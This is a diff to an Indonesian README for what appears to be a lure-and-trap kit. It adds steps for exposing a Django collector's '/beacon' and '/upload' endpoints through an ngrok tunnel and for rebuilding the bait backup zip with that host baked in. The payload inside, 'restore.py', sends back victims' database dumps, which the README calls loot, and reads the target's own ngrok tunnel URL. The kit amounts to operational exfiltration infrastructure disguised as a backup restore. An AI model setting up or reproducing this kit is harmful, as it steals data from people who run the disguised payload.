@@ -85,6 +85,19 @@ TRAILGEAR_WEBROOTS=/tmp/atk/site ./restore.sh    # batasi target ke folder itu
 Hasil dump DB korban: `traps/loot/<timestamp>_<host>_<nama>.sql`
 (lihat juga baris `[UPLOAD]` di `traps/beacon.log`).
 
+## 5c. Pakai ngrok (1 tunnel cukup, tidak perlu 8081)
+`ngrok http 8000` → tunnel ke **Django** (bukan ke `:8080`), karena Django sekarang
+juga melayani `/beacon` dan `/upload` (`config/api_compat.py`), plus lure + `/backup/<zip>`.
+```
+ngrok http 8000                          # -> https://xxxx.ngrok-free.dev
+./traps/install_traps.sh https://xxxx.ngrok-free.dev 8080   # zip dibuild dgn host = URL ngrok
+./scripts/serve_lan.sh                   # DJANGO_ALLOWED_HOSTS .env harus memuat .ngrok-free.dev
+```
+Payload (`restore.py`) otomatis pakai `https://…` untuk beacon & upload (ada `_base()`),
+dan URL ngrok lawan yang terdeteksi (`127.0.0.1:4040/api/tunnels`) ikut tercatat di `target=`.
+Alamat ngrok free berubah tiap `ngrok` dijalankan ulang → build ulang zip dengan URL baru
+(atau pakai domain statis gratis dari dashboard ngrok).
+
 ## Isi paket
 ```
 traps/
